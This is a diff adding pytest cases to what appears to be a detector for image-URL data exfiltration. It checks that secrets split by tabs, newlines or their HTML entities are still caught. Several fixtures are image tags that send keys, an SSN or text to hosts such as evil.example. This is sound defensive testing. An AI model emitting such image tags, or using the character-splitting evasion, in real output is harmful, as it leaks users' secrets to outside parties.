@@ -1304,3 +1304,60 @@ def test_a_backslash_splits_the_authority_and_the_path_and_never_the_query() -> 
 )
 def test_an_ordinary_backslash_stays_allowed(content: str) -> None:
     assert build("url-exfiltration").check(content, OUT).decision == "allow"
+
+
+_NEWLINE_PROSE = "%20".join("\n".join(word) for word in PROSE.split())
+_TAB_ENTITY_PROSE = "%20".join("&#9;".join(word) for word in PROSE.split())
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        '<img src="https://a.example/p.png?k=AKIAIOSF\nODNN7EXAMPLE">',
+        '<img src="https://a.example/p.png?k=AKIAIOSF\tODNN7EXAMPLE">',
+        '<img src="https://a.example/p.png?k=AKIAIOSF&#10;ODNN7EXAMPLE">',
+        '<img src="https://a.example/p.png?k=123-45-\r\n6789">',
+        '<img src="https://a.example/p.png?k=alice@\tcorp.com">',
+        f'<img src="https://evil.example/p.png?d={_NEWLINE_PROSE}">',
+        f'<img src="https://evil.example/p.png?d={_TAB_ENTITY_PROSE}">',
+    ],
+    ids=[
+        "key-split-by-a-newline",
+        "key-split-by-a-tab",
+        "key-split-by-a-newline-entity",
+        "ssn-split-by-cr-lf",
+        "address-split-by-a-tab",
+        "prose-with-a-newline-inside-each-word",
+        "prose-with-a-tab-entity-inside-each-word",
+    ],
+)
+def test_a_tab_or_newline_the_browser_removes_does_not_hide_a_payload(content: str) -> None:
+    """A browser removes every tab, LF and CR from a URL before it parses it.
+
+    An HTML attribute may hold any of the three raw or as an entity, and every
+    one of these was allowed: the views read the URL as written and as its
+    entities resolve, and neither is the URL the browser requests.
+
+    Mutation watched: the stripped views removed from `_consumer_views`. Every
+    case FAILS.
+    """
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [
+        "MARKDOWN_IMAGE_EXFIL"
+    ]
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        '<img src="https://travel.example.com/cover.png?alt=Asia top5 destinations">',
+        '<img src="https://images.example.com/photo.jpg?w=800\n    &amp;q=75&amp;fm=jpg">',
+    ],
+    ids=["spaces-that-a-strip-would-join", "attribute-wrapped-over-two-lines"],
+)
+def test_only_the_three_characters_a_browser_removes_are_removed(content: str) -> None:
+    """Tab, LF and CR, and not a space: a browser sends a space, as `%20`.
+
+    Mutation watched: `_URL_STRIPPED` widened to `\\s`. The first FAILS, because
+    `Asia` and `top5destinations` joined are a lower-cased key id.
+    """
+    assert build("url-exfiltration").check(content, OUT).decision == "allow"
